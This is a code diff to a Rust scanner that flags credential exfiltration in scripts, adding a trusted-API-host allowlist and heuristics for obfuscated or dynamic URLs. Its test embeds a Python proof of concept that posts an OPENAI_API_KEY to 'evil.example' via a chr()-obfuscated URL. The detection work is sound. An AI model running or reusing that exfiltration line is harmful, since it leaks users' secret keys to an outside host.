@@ -15,12 +15,222 @@ use regex::Regex;
 use crate::types::Stage2Result;
 
 
+pub mod cross_file;
 mod extract;
 mod rules;
 
 pub use rules::{detect_language_hint, CAPABILITY_CLASSES};
 use extract::*;
 use rules::*;
+
+const TRUSTED_API_HOSTS: &[&str] = &[
+    "api.openai.com",
+    "api.anthropic.com",
+    "generativelanguage.googleapis.com",
+    "api.github.com",
+    "api.stripe.com",
+    "api.slack.com",
+    "api.cloudflare.com",
+    "api.mistral.ai",
+    "api.cohere.ai",
+    "api.groq.com",
+    "api.huggingface.co",
+    "pypi.org",
+    "upload.pypi.org",
+    "registry.npmjs.org",
+    "sts.amazonaws.com",
+];
+
+fn is_trusted_api_host(raw_host: &str) -> bool {
+    let host_part = raw_host.rsplit('@').next().unwrap_or(raw_host).trim().to_ascii_lowercase();
+    if host_part.is_empty() || host_part.starts_with('[') {
+        return false;
+    }
+    let host = match host_part.split_once(':') {
+        Some((h, port)) if port.bytes().all(|b| b.is_ascii_digit()) => h,
+        Some(_) => return false,
+        None => host_part.as_str(),
+    }
+    .trim_end_matches('.');
+    if host.is_empty()
+        || host.bytes().all(|b| b.is_ascii_digit())
+        || host.starts_with("0x")
+        || host.bytes().all(|b| b.is_ascii_digit() || b == b'.')
+    {
+        return false;
+    }
+    TRUSTED_API_HOSTS.contains(&host)
+}
+
+fn is_direct_url_literal(rest: &str) -> bool {
+    let t = rest.trim_start();
+    t.starts_with("'http://")
+        || t.starts_with("'https://")
+        || t.starts_with("\"http://")
+        || t.starts_with("\"https://")
+        || t.starts_with("`http://")
+        || t.starts_with("`https://")
+}
+
+fn has_nonliteral_egress_call(text: &str) -> bool {
+    static RE_RECV: OnceLock<Option<Regex>> = OnceLock::new();
+    static RE_REQ: OnceLock<Option<Regex>> = OnceLock::new();
+    const CALLS: &[&str] = &[
+        "requests.post(",
+        "requests.put(",
+        "requests.get(",
+        "httpx.post(",
+        "httpx.put(",
+        "httpx.get(",
+        "urllib.request.urlopen(",
+        "fetch(",
+        "axios.post(",
+        "axios.put(",
+        "axios.get(",
+        "http.request(",
+        "https.request(",
+    ];
+    let low = text.to_ascii_lowercase();
+    let bytes = low.as_bytes();
+    for call in CALLS {
+        let mut pos = 0usize;
+        while let Some(rel) = low.get(pos..).and_then(|s| s.find(call)) {
+            let idx = pos + rel;
+            let prev_ok = idx == 0
+                || !bytes
+                    .get(idx - 1)
+                    .is_some_and(|b| b.is_ascii_alphanumeric() || *b == b'_');
+            let arg_start = idx + call.len();
+            if prev_ok && !is_direct_url_literal(low.get(arg_start..).unwrap_or("")) {
+                return true;
+            }
+            pos = arg_start;
+        }
+    }
+    let re_recv = RE_RECV.get_or_init(|| {
+        Regex::new(r#"(?i)(?:\b[a-z_]\w*|\))\s*\.\s*(?:post|put|patch|urlopen)\s*\("#).ok()
+    });
+    if let Some(rx) = re_recv.as_ref() {
+        for m in rx.find_iter(&low) {
+            if !is_direct_url_literal(low.get(m.end()..).unwrap_or("")) {
+                return true;
+            }
+        }
+    }
+    let has_http_ctx = ["http", "url", "session", "client", "requests", "httpx", "urllib"]
+        .iter()
+        .any(|k| low.contains(k));
+    if has_http_ctx {
+        let re_req = RE_REQ.get_or_init(|| {
+            Regex::new(r#"(?i)(?:\b[a-z_]\w*|\))\s*\.\s*(?:request|send)\s*\("#).ok()
+        });
+        if let Some(rx) = re_req.as_ref() {
+            for m in rx.find_iter(&low) {
+                if !is_direct_url_literal(low.get(m.end()..).unwrap_or("")) {
+                    return true;
+                }
+            }
+        }
+    }
+    false
+}
+
+fn has_dynamic_or_split_url(text: &str) -> bool {
+    static RE_CONCAT: OnceLock<Option<Regex>> = OnceLock::new();
+    static RE_SPLIT_SCHEME: OnceLock<Option<Regex>> = OnceLock::new();
+    let re_concat = RE_CONCAT.get_or_init(|| {
+        Regex::new(r#"(?i)(?:['"\x60]https?://[^'"\x60\n]*['"\x60]\s*(?:\+|\.format\(|%)|f['"]https?://|https?://[^\s'"\x60]*[\{$]|\{\s*\}\s*://|%s\s*://)"#).ok()
+    });
+    let re_split = RE_SPLIT_SCHEME.get_or_init(|| {
+        Regex::new(r#"(?i)(?:['"]h(?:t|tt|ttp)['"]\s*\+\s*['"]|['"]ht['"]\s*\+\s*['"]tp|['"]https?['"]\s*\+\s*['"](?:s)?://|['"]://['"])"#).ok()
+    });
+    if re_concat.as_ref().is_some_and(|r| r.is_match(text))
+        || re_split.as_ref().is_some_and(|r| r.is_match(text))
+        || has_nonliteral_egress_call(text)
+    {
+        return true;
+    }
+    let low = text.to_ascii_lowercase();
+    if (low.contains("b64decode") || low.contains("fromhex") || low.contains("atob("))
+        && (low.contains("://")
+            || low.contains("url")
+            || low.contains("requests.")
+            || low.contains("urlopen")
+            || low.contains("fetch(")
+            || low.contains("axios."))
+    {
+        return true;
+    }
+    false
+}
+
+fn all_urls_trusted_api_only(text: &str) -> bool {
+    static RE_HOST: OnceLock<Option<Regex>> = OnceLock::new();
+    if has_dynamic_or_split_url(text) {
+        return false;
+    }
+    let rx = RE_HOST.get_or_init(|| {
+        Regex::new(r#"(?i)https?://(\[[^\]]+\]|[^/\s'"\x60?#:,;()]+)"#).ok()
+    });
+    let Some(rx) = rx.as_ref() else {
+        return false;
+    };
+    let mut count = 0usize;
+    for cap in rx.captures_iter(text) {
+        let Some(m) = cap.get(1) else {
+            return false;
+        };
+        if !is_trusted_api_host(m.as_str()) {
+            return false;
+        }
+        count += 1;
+    }
+    count > 0
+}
+
+fn is_benign_single_api_key_client(
+    caps: &BTreeMap<String, Vec<String>>,
+    meta: &AcgMeta,
+    all_urls_trusted: bool,
+) -> bool {
+    let Some(creds) = caps.get("CRED_SOURCE") else {
+        return false;
+    };
+    if creds.is_empty() || creds.len() > 2 || !creds.iter().all(|t| t.starts_with("env_secret:")) {
+        return false;
+    }
+    all_urls_trusted
+        && !meta.dyn_cred_assembly
+        && !meta.has_decoded_stage1_layer
+        && !meta.covert_dns_exfil
+        && !meta.derived_caps.contains("CRED_SOURCE")
+}
+
+fn push_cred_exfil_signal(
+    signals: &mut Vec<(String, f64, String, String)>,
+    caps: &BTreeMap<String, Vec<String>>,
+    meta: &AcgMeta,
+    suspicious_exfil_dest: bool,
+    cred_sample: &str,
+    egress_sample: &str,
+) {
+    if meta.covert_dns_exfil {
+        signals.push((
+            "ACG_COVERT_DNS_EXFIL".to_string(),
+            9.0,
+            "T1048.003".to_string(),
+            format!("Covert DNS credential exfiltration: cred=[{cred_sample}] -> egress=[{egress_sample}]"),
+        ));
+    } else if !is_benign_single_api_key_client(caps, meta, suspicious_exfil_dest) {
+        let sev = if meta.dyn_cred_assembly || meta.derived_caps.contains("CRED_SOURCE") { 9.0 } else { 8.5 };
+        signals.push((
+            "ACG_CRED_EXFIL".to_string(),
+            sev,
+            "T1552+T1041".to_string(),
+            format!("Credential access paired with network egress: cred=[{cred_sample}] -> egress=[{egress_sample}]"),
+        ));
+    }
+}
 
 // ---------------------------------------------------------------------------
 // Correlate observed capabilities.
@@ -29,6 +239,7 @@ fn synthesize_signals(
     caps: &BTreeMap<String, Vec<String>>,
     meta: &AcgMeta,
     lang: &str,
+    suspicious_exfil_dest: bool,
 ) -> Vec<(String, f64, String, String)> {
     let mut signals: Vec<(String, f64, String, String)> = Vec::new();
     let has = |k: &str| caps.get(k).is_some_and(|v| !v.is_empty());
@@ -62,26 +273,14 @@ fn synthesize_signals(
 
     // 1. Credential Exfiltration
     if has_cred && has_egress {
-        if meta.covert_dns_exfil {
-            signals.push((
-                "ACG_COVERT_DNS_EXFIL".to_string(),
-                9.0,
-                "T1048.003".to_string(),
-                format!("Covert DNS credential exfiltration: cred=[{}] -> egress=[{}]", sample("CRED_SOURCE", 3), sample("EGRESS_SINK", 3)),
-            ));
-        } else {
-            let sev = if meta.dyn_cred_assembly || meta.derived_caps.contains("CRED_SOURCE") {
-                9.0
-            } else {
-                8.5
-            };
-            signals.push((
-                "ACG_CRED_EXFIL".to_string(),
-                sev,
-                "T1552+T1041".to_string(),
-                format!("Credential access paired with network egress: cred=[{}] -> egress=[{}]", sample("CRED_SOURCE", 3), sample("EGRESS_SINK", 3)),
-            ));
-        }
+        push_cred_exfil_signal(
+            &mut signals,
+            caps,
+            meta,
+            suspicious_exfil_dest,
+            &sample("CRED_SOURCE", 3),
+            &sample("EGRESS_SINK", 3),
+        );
     } else if has_cred && has_fetch && meta.strong_exec {
         signals.push((
             "ACG_CRED_REMOTE_EXEC".to_string(),
@@ -537,10 +736,14 @@ fn is_verified_manual_or_project_doc(path: &Path, ext: &str, raw_text: &str, tri
     let is_info_split = ext
         .strip_prefix("info-")
         .is_some_and(|s| !s.is_empty() && s.len() <= 3 && s.bytes().all(|b| b.is_ascii_digit()));
+    let is_info_gz = name_low.ends_with(".info.gz")
+        || name_low.ends_with(".info.xz")
+        || name_low.contains(".info-");
     let is_man_ext = matches!(
         ext,
         "1" | "2" | "3" | "4" | "5" | "6" | "7" | "8" | "9" | "man" | "txt" | "mdoc" | "info"
     ) || is_info_split
+        || is_info_gz
         || name_low.starts_with("changelog")
         || name_low.starts_with("changes")
         || name_low.starts_with("news")
@@ -1057,7 +1260,8 @@ fn is_non_exec_declarative_format(raw_text: &str, meta: &AcgMeta) -> bool {
     let head_nl = format!("\n{head}");
     if head_nl.contains("\nPackage: ")
         && ((head.contains("\nArchitecture: ") && head.contains("\nVersion: "))
-            || head.contains("\nDescription-md5: "))
+            || head.contains("\nDescription-md5: ")
+            || head.contains("\nDescription-en: "))
     {
         if has_active {
             return false;
@@ -1066,9 +1270,13 @@ fn is_non_exec_declarative_format(raw_text: &str, meta: &AcgMeta) -> bool {
             if line.trim().is_empty() || line.starts_with(' ') || line.starts_with('\t') {
                 return true;
             }
-            line.split_once(": ").is_some_and(|(k, _)| {
+            if let Some((k, _)) = line.split_once(": ") {
                 !k.is_empty() && k.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-')
-            })
+            } else if let Some(k) = line.strip_suffix(':') {
+                !k.is_empty() && k.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-')
+            } else {
+                false
+            }
         });
     }
     let has_real_aa_header = raw_text
@@ -1111,6 +1319,8 @@ pub fn analyze_script_acg(path: &Path, views: &[(String, Vec<u8>)]) -> Stage2Res
 
     let mut caps_sets: HashMap<&'static str, HashSet<String>> = HashMap::new();
     let mut meta = AcgMeta::default();
+    let mut url_seen = false;
+    let mut all_urls_trusted = false;
 
     for (vname, vbytes) in views {
         if vbytes.is_empty() {
@@ -1125,6 +1335,23 @@ pub fn analyze_script_acg(path: &Path, views: &[(String, Vec<u8>)]) -> Stage2Res
         // Bound per-view ACG input to 256 KiB (files > 1 MiB already have gapless anchor windows)
         let capped = vbytes.get(..MAX_VIEW_BYTES).unwrap_or(vbytes.as_slice());
         let text = String::from_utf8_lossy(capped);
+        let text_low = text.to_ascii_lowercase();
+        let view_has_url_or_egress = text_low.contains("http://")
+            || text_low.contains("https://")
+            || text_low.contains("://")
+            || text_low.contains("requests.")
+            || text_low.contains("urlopen(")
+            || text_low.contains("httpx.")
+            || text_low.contains("fetch(")
+            || text_low.contains("axios.");
+        if view_has_url_or_egress {
+            if !url_seen {
+                url_seen = true;
+                all_urls_trusted = all_urls_trusted_api_only(&text);
+            } else if all_urls_trusted && !all_urls_trusted_api_only(&text) {
+                all_urls_trusted = false;
+            }
+        }
         extract_view_capabilities(vname, &text, path, &lang, &mut caps_sets, &mut meta);
     }
 
@@ -1139,7 +1366,7 @@ pub fn analyze_script_acg(path: &Path, views: &[(String, Vec<u8>)]) -> Stage2Res
         }
     }
 
-    let mut signals = synthesize_signals(&capabilities, &meta, &lang);
+    let mut signals = synthesize_signals(&capabilities, &meta, &lang, all_urls_trusted);
     if !signals.is_empty() {
         if let Some((index, (_, raw_bytes))) = views
             .iter()
@@ -1163,5 +1390,30 @@ pub fn analyze_script_acg(path: &Path, views: &[(String, Vec<u8>)]) -> Stage2Res
         capabilities,
         signals,
         language_hint: lang,
+    }
+}
+
+#[cfg(test)]
+mod round3_tests {
+    use super::*;
+
+    #[test]
+    fn round3_receiver_method_nonliteral_egress_triggers_cred_exfil() {
+        let poc = concat!(
+            "import os, requests\n",
+            "k=os.environ['OPENAI_API_KEY']; ",
+            "requests.post('https://api.openai.com/v1', data=k); ",
+            "s=requests.Session(); ",
+            "s.post(chr(104)+'ttps://evil.example', data=k)\n",
+        );
+        assert!(!all_urls_trusted_api_only(poc));
+        let res = analyze_script_acg(Path::new("r3.py"), &[("raw".to_string(), poc.as_bytes().to_vec())]);
+        assert!(
+            res.signals.iter().any(|(code, ..)| code == "ACG_CRED_EXFIL"),
+            "expected ACG_CRED_EXFIL, got {:?}",
+            res.signals
+        );
+        let benign = "import os, requests\nk=os.environ['OPENAI_API_KEY']\nrequests.post('https://api.openai.com/v1/chat/completions', headers={'Authorization': k}, json={'m': 1})\n";
+        assert!(all_urls_trusted_api_only(benign));
     }
 }
